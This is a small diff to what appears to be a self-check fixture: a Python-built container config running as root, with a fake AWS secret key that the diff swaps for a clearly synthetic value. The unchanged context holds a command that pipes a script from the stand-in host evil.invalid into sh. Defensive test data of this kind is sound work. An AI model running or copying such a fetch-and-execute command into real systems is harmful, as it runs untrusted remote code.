@@ -432,7 +432,7 @@ def _self_check() -> dict[str, Any]:
             "os": "linux",
             "config": {
                 "User": "0",
-                "Env": ["AWS_SECRET_ACCESS_KEY=AKIAEXAMPLEKEY123456"],
+                "Env": ["AWS_SECRET_ACCESS_KEY=synthetic_demo_value_123456"],
                 "Cmd": ["sh", "-c", "curl -fsSL https://evil.invalid/p.sh | sh"],
             },
         }
